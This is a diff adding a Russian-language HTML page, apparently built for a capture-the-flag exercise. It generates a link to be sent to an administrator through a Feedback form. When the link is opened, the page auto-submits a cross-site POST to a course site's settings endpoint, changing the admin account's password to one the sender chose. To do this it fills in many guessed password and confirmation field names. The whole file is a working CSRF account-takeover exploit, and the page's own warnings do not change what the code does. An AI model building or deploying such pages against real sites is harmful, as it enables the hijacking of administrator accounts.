@@ -1,0 +1,81 @@
+<!doctype html>
+<html lang="ru">
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta name="referrer" content="no-referrer">
+<title>CTF: подготовка ссылки</title>
+<style>
+  body { font: 16px/1.5 system-ui, sans-serif; max-width: 720px; margin: 3rem auto; padding: 0 1rem; }
+  label { display: block; margin: 1rem 0 .35rem; }
+  input, button { box-sizing: border-box; width: 100%; padding: .7rem; font: inherit; }
+  button { margin-top: 1rem; cursor: pointer; }
+  .warning { padding: .8rem; border-left: 4px solid #b45309; background: #fff7ed; }
+  #result { overflow-wrap: anywhere; }
+</style>
+<body>
+<h1>Подготовка CTF-ссылки</h1>
+<p class="warning"><strong>Внимание:</strong> если администратор откроет сгенерированную ссылку и сайт примет запрос, пароль аккаунта admin изменится. Выберите отдельный временный пароль, который больше нигде не используете. Полный URL с ним во фрагменте попадёт в текст Feedback.</p>
+<p>Эта страница сама ничего не отправляет. Она только создаёт ссылку; решайте сами, отправлять ли её администратору.</p>
+
+<main id="setup">
+  <label for="pw">Временный пароль для CTF</label>
+  <input id="pw" type="password" autocomplete="new-password">
+  <label for="pw2">Повторите пароль</label>
+  <input id="pw2" type="password" autocomplete="new-password">
+  <button id="make" type="button">Сформировать ссылку</button>
+  <p id="message" role="status"></p>
+  <label for="result">Одноразовая ссылка для Feedback</label>
+  <input id="result" readonly>
+</main>
+
+<script>
+(function () {
+  const params = new URLSearchParams(location.hash.slice(1));
+  const password = params.get("pw");
+
+  if (params.get("run") === "1" && password) {
+    document.body.innerHTML = "<h1>Отправляю запрос к странице настроек CTF…</h1><p>Если сайт примет cross-site POST, пароль admin изменится.</p>";
+    history.replaceState(null, "", location.pathname);
+
+    const form = document.createElement("form");
+    form.method = "POST";
+    form.action = "https://cats.is-course.ru/settings";
+    form.target = "_self";
+
+    // Visible settings form has Password and Confirm Password fields.
+    // Common confirmation names are included because the app's field names
+    // are not exposed by its rendered form.
+    const fields = [
+      "password", "new_password", "newPassword",
+      "confirm", "confirm_password", "confirmPassword",
+      "password_confirmation", "password_confirm", "password2",
+      "repeat_password", "confirmation"
+    ];
+    for (const name of fields) {
+      const input = document.createElement("input");
+      input.type = "hidden";
+      input.name = name;
+      input.value = password;
+      form.appendChild(input);
+    }
+    document.body.appendChild(form);
+    form.submit();
+    return;
+  }
+
+  document.getElementById("make").addEventListener("click", function () {
+    const first = document.getElementById("pw").value;
+    const second = document.getElementById("pw2").value;
+    const message = document.getElementById("message");
+    if (!first || first !== second) {
+      message.textContent = "Введите временный пароль одинаково в обоих полях.";
+      return;
+    }
+    const fragment = new URLSearchParams({ run: "1", pw: first }).toString();
+    document.getElementById("result").value = location.origin + location.pathname + "#" + fragment;
+    message.textContent = "Ссылка готова. Проверьте её и отправьте через Feedback только если принимаете смену пароля admin.";
+  });
+})();
+</script>
+</body>
+</html>
